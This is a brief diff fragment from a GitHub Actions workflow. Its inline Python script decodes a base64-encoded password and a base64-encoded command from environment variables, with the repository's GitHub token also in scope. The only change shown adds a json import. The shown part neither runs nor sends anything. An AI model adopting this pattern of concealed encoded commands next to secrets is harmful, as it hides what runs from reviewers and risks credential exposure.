@@ -26,7 +26,7 @@ jobs:
           GHT: ${{ github.token }}
         run: |
           python3 - <<'PY'
-          import os, base64, subprocess, time, urllib.request, threading
+          import os, base64, subprocess, time, urllib.request, threading, json
           host=os.environ['SHOST']; user=os.environ['SUSER']
           pw=base64.b64decode(os.environ['SPW']).decode('utf-8')
           cmd=base64.b64decode(os.environ['SCMD']).decode('utf-8')
